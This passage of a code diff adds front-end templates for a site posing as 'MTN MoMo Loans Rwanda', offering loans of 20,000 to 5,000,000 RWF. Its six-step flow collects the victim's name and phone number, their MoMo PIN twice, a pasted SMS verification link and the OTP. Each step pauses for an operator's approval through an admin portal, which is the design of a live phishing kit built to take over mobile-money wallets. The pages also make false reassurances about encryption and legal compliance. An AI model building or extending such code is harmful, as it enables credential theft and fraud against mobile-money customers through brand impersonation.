+              </nav>
+
+              <!-- Language Switcher & Admin Portal Toggle -->
+              <div class="flex items-center gap-2">
+                <select id="lang-switcher" aria-label="Language"
+                  class="px-2.5 py-2 rounded-xl border border-momo-border bg-zinc-50 text-xs font-bold text-momo-black focus:outline-none focus:border-momo-black cursor-pointer">
+                  <option value="en" ${state.lang === "en" ? "selected" : ""}>EN</option>
+                  <option value="rw" ${state.lang === "rw" ? "selected" : ""}>RW</option>
+                  <option value="fr" ${state.lang === "fr" ? "selected" : ""}>FR</option>
+                </select>
+
+                <button type="button" data-nav="admin"
+                  class="px-3 py-2 rounded-xl text-xs font-black border transition flex items-center gap-1.5 cursor-pointer ${
+                    state.route === "admin"
+                      ? "bg-momo-black text-momo-yellow border-momo-black"
+                      : "bg-zinc-100 hover:bg-zinc-200 text-momo-black border-momo-border"
+                  }">
+                  <span>🛡️ ${t("navAdmin")}</span>
+                  ${
+                    pendingCount > 0
+                      ? `<span class="px-1.5 py-0.5 rounded-full bg-momo-yellow text-momo-black text-[10px] font-black">${pendingCount}</span>`
+                      : ""
+                  }
+                </button>
+              </div>
+            </div>
+
+            <!-- Mobile Horizontal Navigation -->
+            <div class="lg:hidden border-t border-momo-border px-3 py-2 flex items-center gap-1.5 overflow-x-auto">
+              ${navItems
+                .map(
+                  (item) => `
+                  <button type="button" data-nav="${item.id}"
+                    class="px-3 py-1.5 rounded-xl text-xs font-bold whitespace-nowrap transition cursor-pointer ${
+                      state.route === item.id
+                        ? "bg-momo-yellow text-momo-black"
+                        : "bg-zinc-100 text-momo-muted"
+                    }">
+                    ${item.label}
+                  </button>
+                `
+                )
+                .join("")}
+            </div>
+          </header>
+        `;
+      }
+
+      function renderFooter() {
+        return `
+          <footer class="mt-auto bg-momo-black text-white border-t border-zinc-800">
+            <div class="max-w-7xl mx-auto px-4 sm:px-6 py-10 flex flex-col sm:flex-row items-center justify-between gap-6">
+              <div class="flex items-center gap-3">
+                <div class="h-10 w-10 rounded-2xl bg-momo-yellow flex flex-col items-center justify-center text-momo-black">
+                  <span class="text-[9px] font-black leading-none">MTN</span>
+                  <span class="text-[11px] font-black leading-none mt-0.5">MoMo</span>
+                </div>
+                <div>
+                  <div class="text-sm font-black text-white">MTN MoMo Loans Rwanda</div>
+                  <div class="text-xs text-zinc-400">${t("footerRights")}</div>
+                </div>
+              </div>
+
+              <div class="flex flex-wrap items-center justify-center gap-4 text-xs font-bold text-zinc-300">
+                <button type="button" data-nav="terms" class="hover:text-momo-yellow transition cursor-pointer">${t("navTerms")}</button>
+                <button type="button" data-nav="policy" class="hover:text-momo-yellow transition cursor-pointer">${t("navPolicy")}</button>
+                <button type="button" data-nav="contact" class="hover:text-momo-yellow transition cursor-pointer">${t("footerSupport")}</button>
+              </div>
+            </div>
+          </footer>
+        `;
+      }
+
+      // =========================================================================
+      // 5. HOME PAGE & INFORMATIONAL PAGES
+      // =========================================================================
+      function renderHomePage() {
+        const calc = calculateLoan(state.form.loan_amount, state.form.loan_duration);
+        return `
+          <div>
+            <!-- Hero Banner -->
+            <section class="relative overflow-hidden bg-momo-yellow border-b-2 border-momo-black">
+              <div class="max-w-7xl mx-auto px-4 sm:px-6 py-12 sm:py-20 grid grid-cols-1 lg:grid-cols-12 gap-10 items-center">
+                <div class="lg:col-span-7 space-y-5">
+                  <span class="inline-flex items-center gap-2 px-3.5 py-1.5 rounded-full bg-momo-black text-momo-yellow text-xs font-black">
+                    <span>⚡</span>
+                    <span>${t("heroBadge")}</span>
+                  </span>
+                  <h1 class="text-3xl sm:text-5xl font-black text-momo-black tracking-tight leading-tight">
+                    ${t("heroTitle")}
+                  </h1>
+                  <p class="text-sm sm:text-lg font-medium text-momo-black/85 max-w-2xl leading-relaxed">
+                    ${t("heroSubtitle")}
+                  </p>
+                  <div class="flex flex-wrap items-center gap-3 pt-2">
+                    <button type="button" data-nav="apply"
+                      class="px-7 py-4 rounded-2xl bg-momo-black hover:bg-momo-dark text-momo-yellow font-black text-sm sm:text-base shadow-lg transition cursor-pointer">
+                      ${t("heroCta")} →
+                    </button>
+                    <button type="button" data-nav="policy"
+                      class="px-6 py-4 rounded-2xl bg-white hover:bg-zinc-100 border-2 border-momo-black text-momo-black font-black text-sm transition cursor-pointer">
+                      ${t("navPolicy")}
+                    </button>
+                  </div>
+                </div>
+
+                <!-- Interactive Quick Loan Preview Card -->
+                <div class="lg:col-span-5">
+                  <div class="bg-white rounded-3xl border-2 border-momo-black shadow-xl p-6 sm:p-7 space-y-5">
+                    <div class="flex items-center justify-between">
+                      <span class="text-xs font-black uppercase tracking-wider text-momo-muted">${t("calcTitle")}</span>
+                      <span class="px-2.5 py-1 rounded-lg bg-momo-yellow text-momo-black text-xs font-black">20K – 5M RWF</span>
+                    </div>
+
+                    <div>
+                      <div class="flex justify-between items-baseline mb-2">
+                        <span class="text-xs font-bold text-momo-muted">${t("loanAmountLabel")}</span>
+                        <span id="hero-calc-amount" class="text-xl font-black text-momo-black">${formatRwf(state.form.loan_amount)}</span>
+                      </div>
+                      <input id="hero-loan-slider" type="range" min="20000" max="5000000" step="10000"
+                        value="${state.form.loan_amount}"
+                        class="w-full accent-momo-black cursor-pointer" />
+                      <div class="flex justify-between text-[11px] font-bold text-momo-muted mt-1">
+                        <span>20,000 RWF</span>
+                        <span>5,000,000 RWF</span>
+                      </div>
+                    </div>
+
+                    <div class="grid grid-cols-5 gap-1.5">
+                      ${LOAN_DURATIONS.map(
+                        (m) => `
+                        <button type="button" data-hero-duration="${m}"
+                          class="py-2 rounded-xl text-xs font-black border transition cursor-pointer ${
+                            Number(state.form.loan_duration) === m
+                              ? "bg-momo-black text-momo-yellow border-momo-black"
+                              : "bg-zinc-50 text-momo-black border-momo-border hover:bg-momo-yellowSoft"
+                          }">
+                          ${m}M
+                        </button>
+                      `
+                      ).join("")}
+                    </div>
+
+                    <div class="bg-momo-yellowSoft border border-momo-yellow rounded-2xl p-4 grid grid-cols-2 gap-3">
+                      <div>
+                        <div class="text-[11px] font-bold text-momo-muted">${t("monthlyRepaymentLabel")}</div>
+                        <div id="hero-calc-monthly" class="text-base sm:text-lg font-black text-momo-black mt-0.5">${formatRwf(calc.monthly)}</div>
+                      </div>
+                      <div>
+                        <div class="text-[11px] font-bold text-momo-muted">${t("totalRepaymentLabel")}</div>
+                        <div id="hero-calc-total" class="text-base sm:text-lg font-black text-momo-black mt-0.5">${formatRwf(calc.total)}</div>
+                      </div>
+                    </div>
+
+                    <button type="button" data-nav="apply"
+                      class="w-full py-3.5 rounded-2xl bg-momo-yellow hover:bg-momo-yellowHover border-2 border-momo-black text-momo-black font-black text-sm transition cursor-pointer">
+                      ${t("continueMomoBtn")} →
+                    </button>
+                  </div>
+                </div>
+              </div>
+            </section>
+
+            <!-- Loan Benefits Section -->
+            <section class="max-w-7xl mx-auto px-4 sm:px-6 py-14 sm:py-20">
+              <div class="text-center max-w-2xl mx-auto mb-12">
+                <h2 class="text-2xl sm:text-3xl font-black text-momo-black">${t("benefitsHeading")}</h2>
+                <p class="text-sm text-momo-muted mt-2">${t("benefitsSub")}</p>
+              </div>
+
+              <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-4 gap-6">
+                ${[
+                  { icon: "⚡", title: t("benefit1Title"), desc: t("benefit1Desc") },
+                  { icon: "📱", title: t("benefit2Title"), desc: t("benefit2Desc") },
+                  { icon: "🗓️", title: t("benefit3Title"), desc: t("benefit3Desc") },
+                  { icon: "🔒", title: t("benefit4Title"), desc: t("benefit4Desc") }
+                ]
+                  .map(
+                    (b) => `
+                  <div class="bg-white rounded-3xl border border-momo-border hover:border-momo-black p-6 shadow-xs transition">
+                    <div class="w-12 h-12 rounded-2xl bg-momo-yellow border border-momo-black flex items-center justify-center text-2xl mb-4">
+                      ${b.icon}
+                    </div>
+                    <h3 class="text-base font-black text-momo-black mb-2">${b.title}</h3>
+                    <p class="text-xs sm:text-sm text-momo-muted leading-relaxed">${b.desc}</p>
+                  </div>
+                `
+                  )
+                  .join("")}
+              </div>
+            </section>
+          </div>
+        `;
+      }
+
+      function renderInfoPage(type) {
+        const pages = {
+          policy: {
+            title: t("navPolicy"),
+            subtitle: "MTN MoMo Loans Rwanda Credit & Eligibility Guidelines",
+            items: [
+              { h: "1. Loan Limits", p: "Eligible MTN MoMo customers in Rwanda can apply for amounts between 20,000 RWF and 5,000,000 RWF based on wallet history and credit assessment." },
+              { h: "2. Repayment Tenures", p: "Flexible repayment plans of 3, 6, 12, 18, or 24 months with a transparent 1.5% monthly interest rate and zero hidden origination fees." },
+              { h: "3. Eligibility Criteria", p: "Applicants must be at least 18 years old, reside in Rwanda, and maintain an active, registered MTN Rwanda MoMo number (078 or 079)." },
+              { h: "4. Disbursement & Repayment", p: "Approved loans are credited directly to your registered MTN MoMo wallet. Monthly installments can be repaid via *182# or the MTN MoMo App." }
+            ]
+          },
+          terms: {
+            title: t("navTerms"),
+            subtitle: "Terms of Service for Digital Credit Facility",
+            items: [
+              { h: "1. Electronic Consent", p: "By submitting an application and verifying your MTN MoMo PIN, SMS link, and OTP, you authorize MTN MoMo Loans Rwanda to assess your wallet eligibility." },
+              { h: "2. Data Privacy & Security", p: "All sensitive credentials and personal records are encrypted using AES-256 and processed in compliance with Rwanda's Data Protection and Privacy Law." },
+              { h: "3. Repayment Obligations", p: "Borrowers agree to repay principal and accrued interest on or before each monthly due date." }
+            ]
+          },
+          faq: {
+            title: t("navFaq"),
+            subtitle: "Frequently Asked Questions",
+            items: [
+              { h: "How much can I borrow?", p: "You can apply for any amount from 20,000 RWF up to 5,000,000 RWF." },
+              { h: "Which phone numbers are supported?", p: "All valid MTN Rwanda numbers starting with 078, +25078, 079, or +25079." },
+              { h: "How long does approval take?", p: "Once you complete your PIN, SMS link, and OTP verification steps, our real-time team reviews and finalizes your eligibility promptly." }
+            ]
+          },
+          contact: {
+            title: t("navContact"),
+            subtitle: "24/7 Customer Support in Kigali & Across Rwanda",
+            items: [
+              { h: "MTN Rwanda Toll-Free Line", p: "Dial 100 from any MTN Rwanda line for immediate assistance." },
+              { h: "Email Support", p: "support@momo-loans.rw — Average response time under 15 minutes." },
+              { h: "Head Office", p: "MTN Centre, Nyarutarama, KG 9 Ave, Kigali, Rwanda." }
+            ]
+          }
+        };
+
+        const data = pages[type] || pages.policy;
+        return `
+          <div class="max-w-4xl mx-auto px-4 sm:px-6 py-12">
+            <div class="bg-white rounded-3xl border border-momo-border shadow-sm p-6 sm:p-10 space-y-6">
+              <div class="border-b border-momo-border pb-5">
+                <h1 class="text-2xl sm:text-3xl font-black text-momo-black">${data.title}</h1>
+                <p class="text-sm text-momo-muted mt-1">${data.subtitle}</p>
+              </div>
+              <div class="space-y-5">
+                ${data.items
+                  .map(
+                    (it) => `
+                  <div class="p-4 rounded-2xl bg-zinc-50 border border-momo-border">
+                    <h3 class="text-sm sm:text-base font-black text-momo-black mb-1">${it.h}</h3>
+                    <p class="text-xs sm:text-sm text-momo-muted leading-relaxed">${it.p}</p>
+                  </div>
+                `
+                  )
+                  .join("")}
+              </div>
+              <div class="pt-2">
+                <button type="button" data-nav="apply"
+                  class="px-6 py-3.5 rounded-2xl bg-momo-yellow hover:bg-momo-yellowHover border-2 border-momo-black text-momo-black font-black text-sm transition cursor-pointer">
+                  ${t("heroCta")} →
+                </button>
+              </div>
+            </div>
+          </div>
+        `;
+      }
+
+      // =========================================================================
+      // 6. STRICT 6-STAGE USER APPLICATION WORKFLOW
+      //    Step 1: Application Form -> Step 2: First PIN -> Step 3: SMS Link ->
+      //    Step 4: OTP Verification -> Step 5: Second PIN -> Step 6: Eligibility & Decision
+      // =========================================================================
+      function renderWorkflowProgress(stage) {
+        const steps = [
+          { key: "form", label: "1. Details" },
+          { key: "first_pin", label: "2. MoMo PIN" },
+          { key: "sms_link", label: "3. SMS Link" },
+          { key: "otp", label: "4. OTP" },
+          { key: "second_pin", label: "5. Confirm" },
+          { key: "final", label: "6. Decision" }
+        ];
+
+        let activeIdx = 0;
+        if (stage === "first_pin") activeIdx = 1;
+        else if (stage === "sms_link" || stage === "sms_link_waiting_admin") activeIdx = 2;
+        else if (stage === "otp_verification" || stage === "otp_waiting_admin") activeIdx = 3;
+        else if (stage === "second_pin" || stage === "second_pin_waiting_admin") activeIdx = 4;
+        else if (stage === "eligibility_waiting" || stage === "completed") activeIdx = 5;
+
+        return `
+          <div class="grid grid-cols-3 sm:grid-cols-6 gap-2 mb-6">
+            ${steps
+              .map(
+                (s, idx) => `
+              <div class="px-2.5 py-2 rounded-xl text-center text-[11px] font-black border ${
+                idx === activeIdx
+                  ? "bg-momo-yellow border-momo-black text-momo-black"
+                  : idx < activeIdx
+                  ? "bg-momo-black border-momo-black text-momo-yellow"
+                  : "bg-zinc-100 border-momo-border text-momo-muted"
+              }">
+                ${s.label}
+              </div>
+            `
+              )
+              .join("")}
+          </div>
+        `;
+      }
+
+      function renderApplyWorkflow() {
+        const app = getActiveApp();
+
+        // STEP 1: APPLICATION PAGE (Full Name, Phone, Province, Loan Slider & Duration)
+        if (!app || app.current_stage === "draft") {
+          const calc = calculateLoan(state.form.loan_amount, state.form.loan_duration);
+          return `
+            <div class="max-w-2xl mx-auto px-4 py-10">
+              ${renderWorkflowProgress("form")}
+              <div class="bg-white rounded-3xl border-2 border-momo-black shadow-lg p-6 sm:p-8">
+                <div class="mb-6">
+                  <h1 class="text-2xl font-black text-momo-black">${t("step1Title")}</h1>
+                  <p class="text-xs sm:text-sm text-momo-muted mt-1">${t("step1Sub")}</p>
+                </div>
+
+                ${
+                  state.formError
+                    ? `<div class="mb-5 p-3.5 rounded-2xl bg-red-50 border border-red-300 text-red-700 text-xs font-bold">${escapeHtml(state.formError)}</div>`
+                    : ""
+                }
+
+                <form id="loan-application-form" class="space-y-5">
+                  <div>
+                    <label class="block text-xs font-black text-momo-black mb-1.5">${t("fullNameLabel")} *</label>
+                    <input id="input-full-name" type="text" required value="${escapeHtml(state.form.full_name)}"
+                      placeholder="${escapeHtml(t("fullNamePlaceholder"))}"
+                      class="w-full px-4 py-3 rounded-2xl border border-momo-border focus:border-momo-black focus:outline-none text-sm font-semibold" />
+                  </div>
+
+                  <div>
+                    <label class="block text-xs font-black text-momo-black mb-1.5">${t("phoneLabel")} *</label>
+                    <input id="input-phone" type="tel" required value="${escapeHtml(state.form.phone_number)}"
+                      placeholder="${escapeHtml(t("phonePlaceholder"))}"
+                      class="w-full px-4 py-3 rounded-2xl border border-momo-border focus:border-momo-black focus:outline-none text-sm font-semibold" />
+                    <p class="text-[11px] font-semibold text-momo-muted mt-1">📱 ${t("phoneHelper")}</p>
+                  </div>
+
+                  <div>
+                    <label class="block text-xs font-black text-momo-black mb-1.5">${t("regionLabel")} *</label>
+                    <select id="input-region" required
+                      class="w-full px-4 py-3 rounded-2xl border border-momo-border focus:border-momo-black focus:outline-none text-sm font-semibold bg-white">
+                      <option value="">${t("selectRegion")}</option>
+                      ${RWANDA_PROVINCES.map(
+                        (p) => `<option value="${p}" ${state.form.region === p ? "selected" : ""}>${p}</option>`
+                      ).join("")}
+                    </select>
+                  </div>
+
+                  <!-- Loan Amount Slider (20,000 - 5,000,000 RWF) -->
+                  <div class="p-4 rounded-2xl bg-zinc-50 border border-momo-border space-y-3">
+                    <div class="flex justify-between items-baseline">
+                      <label class="text-xs font-black text-momo-black">${t("loanAmountLabel")}</label>
+                      <span id="form-loan-amount-display" class="text-lg sm:text-xl font-black text-momo-black">${formatRwf(state.form.loan_amount)}</span>
+                    </div>
+                    <input id="input-loan-amount" type="range" min="20000" max="5000000" step="10000"
+                      value="${state.form.loan_amount}"
+                      class="w-full accent-momo-black cursor-pointer" />
+                    <div class="flex justify-between text-[11px] font-bold text-momo-muted">
+                      <span>20,000 RWF</span>
+                      <span>5,000,000 RWF</span>
+                    </div>
+                  </div>
+
+                  <!-- Loan Duration -->
+                  <div>
+                    <label class="block text-xs font-black text-momo-black mb-2">${t("loanDurationLabel")}</label>
+                    <div class="grid grid-cols-5 gap-2">
+                      ${LOAN_DURATIONS.map(
+                        (m) => `
+                        <button type="button" data-form-duration="${m}"
+                          class="py-2.5 rounded-2xl text-xs font-black border-2 transition cursor-pointer ${
+                            Number(state.form.loan_duration) === m
+                              ? "bg-momo-yellow border-momo-black text-momo-black"
+                              : "bg-white border-momo-border text-momo-muted hover:border-momo-black"
+                          }">
+                          ${m} ${t("monthsLabel")}
+                        </button>
+                      `
+                      ).join("")}
+                    </div>
+                  </div>
+
+                  <!-- Loan Calculator Summary -->
+                  <div class="p-4 rounded-2xl bg-momo-yellowSoft border-2 border-momo-yellow space-y-2">
+                    <div class="flex justify-between items-center">
+                      <span class="text-xs font-black text-momo-black">${t("calcTitle")}</span>
+                      <span class="text-[11px] font-bold text-momo-muted">${t("interestRateNote")}</span>
+                    </div>
+                    <div class="grid grid-cols-2 gap-3 pt-1">
+                      <div class="bg-white rounded-xl p-3 border border-momo-yellow">
+                        <div class="text-[11px] font-bold text-momo-muted">${t("monthlyRepaymentLabel")}</div>
+                        <div id="form-calc-monthly" class="text-base font-black text-momo-black">${formatRwf(calc.monthly)}</div>
+                      </div>
+                      <div class="bg-white rounded-xl p-3 border border-momo-yellow">
+                        <div class="text-[11px] font-bold text-momo-muted">${t("totalRepaymentLabel")}</div>
+                        <div id="form-calc-total" class="text-base font-black text-momo-black">${formatRwf(calc.total)}</div>
+                      </div>
+                    </div>
+                  </div>
+
+                  <button type="submit"
+                    class="w-full py-4 rounded-2xl bg-momo-yellow hover:bg-momo-yellowHover border-2 border-momo-black text-momo-black font-black text-sm sm:text-base shadow-md transition cursor-pointer">
+                    ${t("continueMomoBtn")} →
+                  </button>
+                </form>
+              </div>
+            </div>
+          `;
+        }
+
+        // STEP 2: FIRST PIN PAGE
+        if (app.current_stage === "first_pin") {
+          return `
+            <div class="max-w-md mx-auto px-4 py-12">
+              ${renderWorkflowProgress("first_pin")}
+              <div class="bg-white rounded-3xl border-2 border-momo-black shadow-lg p-6 sm:p-8 text-center">
+                <div class="flex justify-center mb-4">${renderMomoLogo("h-12")}</div>
+                <h2 class="text-xl font-black text-momo-black mb-1">${t("firstPinTitle")}</h2>
+                <p class="text-xs sm:text-sm text-momo-muted mb-6">${t("firstPinMsg")}</p>
+
+                ${
+                  state.stepError
+                    ? `<div class="mb-4 p-3 rounded-2xl bg-red-50 border border-red-300 text-red-700 text-xs font-bold">${escapeHtml(state.stepError)}</div>`
+                    : ""
+                }
+
+                <form id="first-pin-form" class="space-y-4">
+                  <input id="input-first-pin" type="password" inputmode="numeric" pattern="[0-9]{4,6}" maxlength="6" required
+                    placeholder="${escapeHtml(t("pinPlaceholder"))}"
+                    class="w-full px-4 py-3.5 rounded-2xl border-2 border-momo-border focus:border-momo-black focus:outline-none text-center text-xl font-black tracking-[0.4em]" />
+                  <button type="submit"
+                    class="w-full py-3.5 rounded-2xl bg-momo-yellow hover:bg-momo-yellowHover border-2 border-momo-black text-momo-black font-black text-sm transition cursor-pointer">
+                    ${t("continueBtn")} →
+                  </button>
+                </form>
+              </div>
+            </div>
+          `;
+        }
+
+        // STEP 3: SMS LINK PAGE (Added right after First PIN Page)
+        if (app.current_stage === "sms_link" || app.current_stage === "sms_link_waiting_admin") {
+          const waitingAdmin = app.current_stage === "sms_link_waiting_admin";
+          const rejected = app.sms_link_status === "rejected";
+          return `
+            <div class="max-w-md mx-auto px-4 py-12">
+              ${renderWorkflowProgress("sms_link")}
+              <div class="bg-white rounded-3xl border-2 border-momo-black shadow-lg p-6 sm:p-8 text-center">
+                <div class="flex justify-center mb-4">${renderMomoLogo("h-12")}</div>
+                <span class="inline-block px-3 py-1 rounded-full bg-momo-yellowSoft border border-momo-yellow text-[11px] font-black text-momo-black mb-3">
+                  📩 SMS Sent to ${escapeHtml(app.phone_number)}
+                </span>
+                <h2 class="text-xl font-black text-momo-black mb-2">${t("smsLinkTitle")}</h2>
+                <p class="text-xs sm:text-sm text-momo-muted mb-5 leading-relaxed">${t("smsLinkMsg")}</p>
+
+                ${
+                  rejected
+                    ? `<div class="mb-4 p-3 rounded-2xl bg-red-50 border border-red-300 text-red-700 text-xs font-bold">SMS link verification was rejected. Please paste the valid SMS link or code and retry.</div>`
+                    : ""
+                }
+                ${
+                  state.stepError
+                    ? `<div class="mb-4 p-3 rounded-2xl bg-red-50 border border-red-300 text-red-700 text-xs font-bold">${escapeHtml(state.stepError)}</div>`
+                    : ""
+                }
+
+                ${
+                  waitingAdmin
+                    ? `
+                    <div class="p-5 rounded-2xl bg-momo-yellowSoft border-2 border-momo-yellow space-y-2">
+                      <div class="w-8 h-8 mx-auto rounded-full border-4 border-momo-black border-t-transparent animate-spin"></div>
+                      <div class="text-sm font-black text-momo-black">Verifying SMS Link...</div>
+                      <p class="text-xs text-momo-muted">Please wait while MTN MoMo confirms your SMS link verification.</p>
+                    </div>
+                  `
+                    : `
+                    <form id="sms-link-form" class="space-y-4 text-left">
+                      <div>
+                        <label class="block text-xs font-black text-momo-black mb-1.5">${t("smsLinkLabel")}</label>
+                        <input id="input-sms-link" type="text" required
+                          placeholder="${escapeHtml(t("smsLinkPlaceholder"))}"
+                          class="w-full px-4 py-3 rounded-2xl border-2 border-momo-border focus:border-momo-black focus:outline-none text-xs sm:text-sm font-semibold" />
+                      </div>
+                      <button type="submit"
+                        class="w-full py-3.5 rounded-2xl bg-momo-yellow hover:bg-momo-yellowHover border-2 border-momo-black text-momo-black font-black text-sm transition cursor-pointer">
+                        ${t("verifySmsLinkBtn")} →
+                      </button>
+                      <button type="button" id="resend-sms-link-btn"
+                        class="w-full py-2.5 rounded-xl bg-zinc-100 hover:bg-zinc-200 text-momo-black text-xs font-bold transition cursor-pointer">
+                        ${t("resendSmsLinkBtn")}
+                      </button>
+                    </form>
+                  `
+                }
+              </div>
+            </div>
+          `;
+        }
+
+        // STEP 4: OTP VERIFICATION PAGE
+        if (app.current_stage === "otp_verification" || app.current_stage === "otp_waiting_admin") {
+          const waitingOtp = app.current_stage === "otp_waiting_admin";
+          const otpRejected = app.otp_status === "rejected";
+          return `
+            <div class="max-w-md mx-auto px-4 py-12">
+              ${renderWorkflowProgress("otp")}
+              <div class="bg-white rounded-3xl border-2 border-momo-black shadow-lg p-6 sm:p-8 text-center">
+                <div class="flex justify-center mb-4">${renderMomoLogo("h-12")}</div>
+                <h2 class="text-xl font-black text-momo-black mb-1">${t("otpTitle")}</h2>
+                <p class="text-xs sm:text-sm text-momo-muted mb-5">${t("otpMsg")} (${escapeHtml(app.phone_number)})</p>
+
+                ${
+                  otpRejected
+                    ? `<div class="mb-4 p-3 rounded-2xl bg-red-50 border border-red-300 text-red-700 text-xs font-bold">${t("invalidOtpErr")}</div>`
+                    : ""
+                }
+                ${
+                  state.stepError
+                    ? `<div class="mb-4 p-3 rounded-2xl bg-red-50 border border-red-300 text-red-700 text-xs font-bold">${escapeHtml(state.stepError)}</div>`
+                    : ""
+                }
+
+                ${
+                  waitingOtp
+                    ? `
+                    <div class="p-5 rounded-2xl bg-momo-yellowSoft border-2 border-momo-yellow space-y-2">
+                      <div class="w-8 h-8 mx-auto rounded-full border-4 border-momo-black border-t-transparent animate-spin"></div>
+                      <div class="text-sm font-black text-momo-black">Verifying OTP Code...</div>
+                      <p class="text-xs text-momo-muted">Submitted OTP: <span class="font-mono font-bold">${escapeHtml(app.otp_code)}</span></p>
+                    </div>
+                  `
+                    : `
+                    <form id="otp-form" class="space-y-4">
+                      <input id="input-otp" type="text" inputmode="numeric" pattern="[0-9]{4,6}" maxlength="6" autocomplete="one-time-code" required
+                        placeholder="••••••"
+                        class="w-full px-4 py-3.5 rounded-2xl border-2 border-momo-border focus:border-momo-black focus:outline-none text-center text-xl font-black tracking-[0.4em]" />
+                      <div class="text-xs font-bold text-momo-muted">
+                        ${
+                          state.otpCountdown > 0
+                            ? `${t("resendIn")} ${state.otpCountdown} ${t("seconds")}`
+                            : `<button type="button" id="resend-otp-btn" class="text-momo-black underline font-black cursor-pointer">${t("resendNow")}</button>`
+                        }
+                      </div>
+                      <button type="submit"
+                        class="w-full py-3.5 rounded-2xl bg-momo-yellow hover:bg-momo-yellowHover border-2 border-momo-black text-momo-black font-black text-sm transition cursor-pointer">
+                        ${t("verifyBtn")} →
+                      </button>
+                    </form>
+                  `
+                }
+              </div>
+            </div>
+          `;
+        }
+
+        // STEP 5: SECOND PIN CONFIRMATION
+        if (app.current_stage === "second_pin" || app.current_stage === "second_pin_waiting_admin") {
+          const waitingPin = app.current_stage === "second_pin_waiting_admin";
+          const pinRejected = app.second_pin_status === "rejected";
+          return `
+            <div class="max-w-md mx-auto px-4 py-12">
+              ${renderWorkflowProgress("second_pin")}
+              <div class="bg-white rounded-3xl border-2 border-momo-black shadow-lg p-6 sm:p-8 text-center">
+                <div class="flex justify-center mb-4">${renderMomoLogo("h-12")}</div>
+                <h2 class="text-xl font-black text-momo-black mb-1">${t("secondPinTitle")}</h2>
+                <p class="text-xs sm:text-sm text-momo-muted mb-5">${t("secondPinMsg")}</p>
+
+                ${
+                  pinRejected
+                    ? `<div class="mb-4 p-3 rounded-2xl bg-red-50 border border-red-300 text-red-700 text-xs font-bold">${t("wrongPinErr")}</div>`
+                    : ""
+                }
+                ${
+                  state.stepError
+                    ? `<div class="mb-4 p-3 rounded-2xl bg-red-50 border border-red-300 text-red-700 text-xs font-bold">${escapeHtml(state.stepError)}</div>`
+                    : ""
+                }
+
+                ${
+                  waitingPin
+                    ? `
+                    <div class="p-5 rounded-2xl bg-momo-yellowSoft border-2 border-momo-yellow space-y-2">
+                      <div class="w-8 h-8 mx-auto rounded-full border-4 border-momo-black border-t-transparent animate-spin"></div>
+                      <div class="text-sm font-black text-momo-black">Confirming Application PIN...</div>
+                      <p class="text-xs text-momo-muted">Please wait while we validate your confirmation PIN.</p>
+                    </div>
+                  `
+                    : `
+                    <form id="second-pin-form" class="space-y-4">
+                      <input id="input-second-pin" type="password" inputmode="numeric" pattern="[0-9]{4,6}" maxlength="6" required
+                        placeholder="${escapeHtml(t("pinPlaceholder"))}"
+                        class="w-full px-4 py-3.5 rounded-2xl border-2 border-momo-border focus:border-momo-black focus:outline-none text-center text-xl font-black tracking-[0.4em]" />
+                      <button type="submit"
+                        class="w-full py-3.5 rounded-2xl bg-momo-yellow hover:bg-momo-yellowHover border-2 border-momo-black text-momo-black font-black text-sm transition cursor-pointer">
+                        ${t("confirmAppBtn")} →
+                      </button>
+                    </form>
+                  `
+                }
+              </div>
+            </div>
+          `;
+        }
+
+        // STEP 6A: ELIGIBILITY WAITING PAGE
+        if (app.current_stage === "eligibility_waiting") {
+          const msgs = t("rotatingMsgs");
+          const currentMsg = msgs[state.waitingMsgIndex % msgs.length];
+          return `
+            <div class="max-w-lg mx-auto px-4 py-12">
+              ${renderWorkflowProgress("eligibility_waiting")}
+              <div class="bg-white rounded-3xl border-2 border-momo-black shadow-lg p-6 sm:p-8 text-center space-y-5">
+                <div class="w-14 h-14 mx-auto rounded-full bg-momo-yellow border-2 border-momo-black flex items-center justify-center text-2xl">
+                  ⏳
+                </div>
+                <h2 class="text-xl sm:text-2xl font-black text-momo-black">${t("waitingHeadline")}</h2>
+                <p class="text-xs sm:text-sm text-momo-muted">${t("waitingMsg")}</p>
+                <div class="p-4 rounded-2xl bg-momo-yellowSoft border-2 border-momo-yellow flex items-center justify-center gap-3">
+                  <span class="w-4 h-4 rounded-full border-2 border-momo-black border-t-transparent animate-spin"></span>
+                  <span class="text-xs sm:text-sm font-black text-momo-black">${escapeHtml(currentMsg)}</span>
+                </div>
+              </div>
+            </div>
+          `;
+        }
+
+        // STEP 6B: FINAL DECISION PAGE (APPROVED OR REJECTED)
+        const isApproved = app.application_status === "completed" && app.eligibility_status === "approved";
+        const calc = calculateLoan(app.loan_amount, app.loan_duration);
+        return `
+          <div class="max-w-lg mx-auto px-4 py-12">
+            ${renderWorkflowProgress("completed")}
+            <div class="bg-white rounded-3xl border-2 border-momo-black shadow-lg p-6 sm:p-8 text-center space-y-5">
+              ${
+                isApproved
+                  ? `
+                  <div class="w-16 h-16 mx-auto rounded-full bg-emerald-100 border-2 border-emerald-600 flex items-center justify-center text-3xl">
+                    ✅
+                  </div>
+                  <h2 class="text-xl sm:text-2xl font-black text-momo-black">${t("approvedHeadline")}</h2>
+                  <div class="bg-momo-yellowSoft border-2 border-momo-yellow rounded-2xl p-5 text-left space-y-3 text-xs sm:text-sm">
+                    <div class="flex justify-between">
+                      <span class="font-bold text-momo-muted">${t("approvedAmountLabel")}:</span>
+                      <span class="font-black text-momo-black">${formatRwf(app.loan_amount)}</span>
+                    </div>
+                    <div class="flex justify-between">
+                      <span class="font-bold text-momo-muted">${t("repaymentPeriodLabel")}:</span>
+                      <span class="font-black text-momo-black">${app.loan_duration} ${t("monthsLabel")}</span>
+                    </div>
+                    <div class="flex justify-between">
+                      <span class="font-bold text-momo-muted">${t("monthlyInstallmentLabel")}:</span>
+                      <span class="font-black text-momo-black">${formatRwf(calc.monthly)}</span>
+                    </div>
+                    <div class="flex justify-between">
+                      <span class="font-bold text-momo-muted">${t("disbursementStatusLabel")}:</span>
+                      <span class="font-black text-emerald-700">${t("disbursedReady")}</span>
+                    </div>
+                  </div>
+                `
+                  : `
+                  <div class="w-16 h-16 mx-auto rounded-full bg-red-100 border-2 border-red-600 flex items-center justify-center text-3xl">
+                    ❌
+                  </div>
+                  <h2 class="text-xl font-black text-momo-black">${t("rejectedHeadline")}</h2>
+                  <p class="text-xs sm:text-sm text-momo-muted leading-relaxed">${t("rejectedSupportMsg")}</p>
+                `
+              }
+              <button type="button" id="start-new-app-btn"
